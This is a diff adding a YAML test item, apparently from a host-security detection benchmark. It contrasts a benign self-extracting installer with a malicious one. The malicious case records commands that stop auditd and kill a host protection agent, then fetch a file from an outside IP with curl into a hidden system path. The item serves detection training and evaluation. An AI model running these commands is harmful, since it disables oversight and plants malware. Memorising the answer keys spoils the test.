@@ -1,0 +1,52 @@
+title: 带大段编码内容的安装脚本
+asks: 编码本身不说明好坏，要看解出来的东西去了哪里、做了什么
+attack: [T1027, T1140, T1562.001]
+split: dev
+host: amf-node-04
+clock: 2026-11-18 15:50
+target: {path: /tmp/oam-setup.run, type: script}
+common:
+  - {at: -5m, login: ops-wang, from: 10.20.4.5, how: 公钥, result: success}
+  - {at: -1m, file: /tmp/oam-setup.run, did: create, sha: target}
+  - {at: 0s, run: 'sudo bash /tmp/oam-setup.run', as: ops-wang, euid: root, id: setup}
+  - {at: 1s, run: 'base64 -d', as: root, by: setup}
+  - at: 9m
+    content: /tmp/oam-setup.run
+    text: |
+      #!/bin/bash
+      # OAM toolkit self-extracting installer
+      sed '1,/^__DATA__$/d' "$0" | base64 -d | <<SINK>>
+      exit 0
+      __DATA__
+      H4sIAAAAAAAAA+w9a3PbRpL5rF8xlrdiyqYoUm...（后略）
+cases:
+  a:
+    title: 解出来是一个工具包
+    answer: benign
+    why: 编码内容被解压到工具目录，落下的是程序和许可文件，之后只查看了版本。
+    trap: 大段编码加解码执行，看着像在藏恶意代码；自解压安装包都是这种结构。
+    with: {SINK: tar xz -C /opt/oam-tools}
+    key:
+      - {fact: 解出的内容是解压到工具目录, text: ['/opt/oam-tools']}
+      - {fact: 之后只查看了版本, text: ['oamctl']}
+    facts:
+      - {at: 1s, run: 'tar xz -C /opt/oam-tools', as: root, id: tar, by: setup}
+      - {at: 2s, file: /opt/oam-tools/bin/oamctl, did: create, by: tar}
+      - {at: 2s, file: /opt/oam-tools/LICENSE, did: create, by: tar}
+      - {at: 40s, run: '/opt/oam-tools/bin/oamctl version', as: ops-wang}
+  b:
+    title: 解出来直接执行，先关掉安全软件
+    answer: malicious
+    why: 解码后的内容没有落盘，直接交给 shell 执行，随后停掉审计和主机防护，再从外部下载文件藏进系统目录。
+    with: {SINK: bash}
+    key:
+      - {fact: 停掉主机防护和审计, text: ['hids-agent', 'auditd']}
+      - {fact: 从外部下载隐藏文件, text: ['198.51.100.23']}
+    facts:
+      - {at: 1s, run: 'bash', as: root, id: inner, by: setup}
+      - {at: 3s, run: 'systemctl stop auditd', as: root, by: inner}
+      - {at: 4s, run: 'pkill -f hids-agent', as: root, by: inner}
+      - {at: 5s, run: 'curl -s http://198.51.100.23/a -o /usr/lib/.a', as: root, id: get, by: inner}
+      - {at: 5s, connect: '198.51.100.23:80', by: get}
+      - {at: 6s, file: /usr/lib/.a, did: create, by: get}
+      - {at: 7s, run: 'chmod 755 /usr/lib/.a', as: root, by: inner}
